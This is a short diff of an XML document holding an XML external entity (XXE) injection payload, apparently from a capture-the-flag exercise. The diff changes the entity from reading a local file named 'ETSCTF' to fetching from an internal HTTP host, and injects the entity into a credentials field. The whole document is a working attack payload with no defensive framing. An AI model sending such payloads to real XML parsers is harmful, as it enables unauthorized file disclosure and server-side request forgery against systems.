@@ -1,6 +1,6 @@
 <?xml version="1.0"?>
 <!DOCTYPE test [
-    <!ENTITY xxe SYSTEM "file:///ETSCTF">
+    <!ENTITY xxe SYSTEM "http://10.10.0.5:8000">
 ]>
 <creds>
     <user>&xxe;</user>
